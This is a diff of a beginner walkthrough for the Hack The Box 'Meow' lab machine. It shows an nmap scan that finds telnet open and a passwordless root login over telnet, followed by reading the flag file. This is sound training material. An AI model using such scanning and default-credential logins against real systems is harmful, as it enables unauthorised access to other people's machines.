@@ -7,7 +7,7 @@
 - **Operating System:** Linux
 
 
----
+------------------------------------------
 ## Introduction
 
 Meow is a beginner-friendly Linux machine available
@@ -16,7 +16,7 @@ in the Starting Point section of Hack The Box.
 This machine introduces some fundamental concepts
 of penetration testing and provides an opportunity
 to practice basic networking and Linux skills.
-
+------------------------------------------
 ## Environment Setup
 
 Before starting the assessment, I needed to establish
@@ -37,15 +37,26 @@ local configuration.
 After launching Pwnbox, I started the Meow machine
 and obtained its assigned IP address.
 
-## ُ 3. Reconnaissance
+## ُ 3. First Step
 
 we will start by using nmap , Nmap is a very powerful tool for network discovery and enumeration 
 I will use this command : 
-## nmap -sV <target_Ip>
 
+nmap -sV 10.129.18.253
+Starting Nmap 7.991 ( https://nmap.org ) at 2026-12-19 11:13 -0500
+Nmap scan report for 10.129.18.253
+Host is up (0.27s latency).
+Not shown: 999 closed tcp ports (reset)
+PORT   STATE SERVICE VERSION
+23/tcp open  telnet  Linux telnetd
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
 
-## 3. Enumeration
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 13.03 seconds
 
+-----------------------------------------------------------------------------------
+## 3. Second Step
+### so we found that telnet is opened we will se telnet help :
 telnet --help 
 Usage: telnet [OPTION...] [HOST [PORT]]
 Login to remote system HOST (optionally, on service port PORT)
@@ -85,7 +96,51 @@ Mandatory or optional arguments to long options are also mandatory or optional
 for any corresponding short options.
 
 Report bugs to <bug-inetutils@gnu.org>.
-                                                                                                                                                             
+
+-----------------------------------------------------------------------------------
+##at this time we will try to connect to telnet and we will try default credentials for eg. root , admin , administrator
+
+telnet -l root 10.129.18.253
+Trying 10.129.18.253...
+Connected to 10.129.18.253.
+Escape character is '^]'.
+Welcome to Ubuntu 20.04.2 LTS (GNU/Linux 5.4.0-77-generic x86_64)
+
+ * Documentation:  https://help.ubuntu.com
+ * Management:     https://landscape.canonical.com
+ * Support:        https://ubuntu.com/advantage
+
+  System information as of Sat 19 Dec 2026 04:20:14 PM UTC
+
+  System load:           0.0
+  Usage of /:            41.7% of 7.75GB
+  Memory usage:          4%
+  Swap usage:            0%
+  Processes:             135
+  Users logged in:       0
+  IPv4 address for eth0: 10.129.18.253
+  IPv6 address for eth0: dead:beef::a0de:adff:fecc:e521
+
+ * Super-optimized for small spaces - read how we shrank the memory
+   footprint of MicroK8s to make it the smallest full K8s around.
+
+   https://ubuntu.com/blog/microk8s-memory-optimisation
+
+75 updates can be applied immediately.
+31 of these updates are standard security updates.
+To see these additional updates run: apt list --upgradable
+
+
+The list of available updates is more than a week old.
+To check for new updates run: sudo apt update
+Ubuntu comes with ABSOLUTELY NO WARRANTY, to the extent permitted by
+applicable law.
+
+
+Last login: Mon Sep  6 15:15:23 UTC 2021 from 10.10.14.18 on pts/0
+root@Meow:~# ls
+flag.txt  snap
+root@Meow:~# cat flag.txt
 
 ## 4. Lessons Learned
 
